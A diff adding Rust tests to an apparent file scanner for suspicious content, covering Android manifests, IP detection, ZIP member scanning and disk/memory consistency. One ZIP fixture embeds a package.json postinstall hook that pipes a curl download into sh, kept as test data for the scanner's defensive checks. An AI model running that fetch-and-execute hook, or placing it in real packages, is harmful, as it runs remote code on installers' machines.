@@ -117,3 +117,79 @@ fn url_secrets_stay_local() {
     assert!(out.contains("example.invalid"));
     assert!(!out.contains("secret") && !out.contains("private") && !out.contains("token"));
 }
+
+// Minimal Android binary XML with a UTF-8 string pool and three start/end tag pairs.
+#[test]
+fn binary_android_manifest() {
+    let mut zip = zip::ZipWriter::new(std::io::Cursor::new(Vec::new()));
+    zip.start_file(
+        "AndroidManifest.xml",
+        zip::write::SimpleFileOptions::default(),
+    )
+    .unwrap();
+    zip.write_all(include_bytes!("manifest.axml")).unwrap();
+    let r = fixture("app.apk", &zip.finish().unwrap().into_inner());
+    for v in [
+        "package=com.example.sentinel",
+        "minSdkVersion=24",
+        "android.permission.READ_SMS",
+    ] {
+        assert!(r.facts.iter().any(|f| f.value == v), "{r:?}");
+    }
+}
+#[test]
+fn namespace_separators_are_not_ip_addresses() {
+    let r = fixture(
+        "lib.rs",
+        b"use std::fs; use crate::ai; use core::fmt; :: [::1] 2001:db8::1",
+    );
+    let ips: Vec<_> = r
+        .facts
+        .iter()
+        .filter(|f| f.group == "IP")
+        .map(|f| f.value.as_str())
+        .collect();
+    assert_eq!(ips, ["::1", "2001:db8::1"]);
+}
+#[test]
+fn disk_and_memory_agree() {
+    let d = tempdir().unwrap();
+    let p = d.path().join("project");
+    fs::create_dir_all(p.join("lib")).unwrap();
+    let bytes = b"eval('ok')\n# 192.0.2.1";
+    fs::write(p.join("lib/test.py"), bytes).unwrap();
+    fs::write(p.join("lib.md"), b"hello").unwrap();
+    assert_eq!(
+        scan(p.join("lib/test.py")).unwrap().dossier(),
+        sentinel_core::scan_bytes("test.py", bytes)
+            .unwrap()
+            .dossier()
+    );
+    let mem = sentinel_core::scan_virtual_files(
+        "project",
+        vec![
+            ("lib.md".into(), b"hello".to_vec()),
+            ("lib/test.py".into(), bytes.to_vec()),
+        ],
+    )
+    .unwrap();
+    assert_eq!(scan(p).unwrap().dossier(), mem.dossier())
+}
+#[test]
+fn zip_scans_members_without_extracting() {
+    let mut zip = zip::ZipWriter::new(std::io::Cursor::new(Vec::new()));
+    zip.start_file("lib/package.json", zip::write::SimpleFileOptions::default())
+        .unwrap();
+    zip.write_all(br#"{"postinstall":"curl https://example.invalid | sh"}"#)
+        .unwrap();
+    let r = fixture("download.zip", &zip.finish().unwrap().into_inner());
+    assert_eq!(r.kind, "ZIP");
+    assert_eq!(r.score, 67);
+    assert!(r.facts[0].at.starts_with("download.zip!lib/package.json"))
+}
+
+#[test]
+fn manifest_version_is_not_an_ip() {
+    let r = fixture("app.manifest", br#"<assembly version="5.1.0.0" />"#);
+    assert!(r.facts.is_empty());
+}
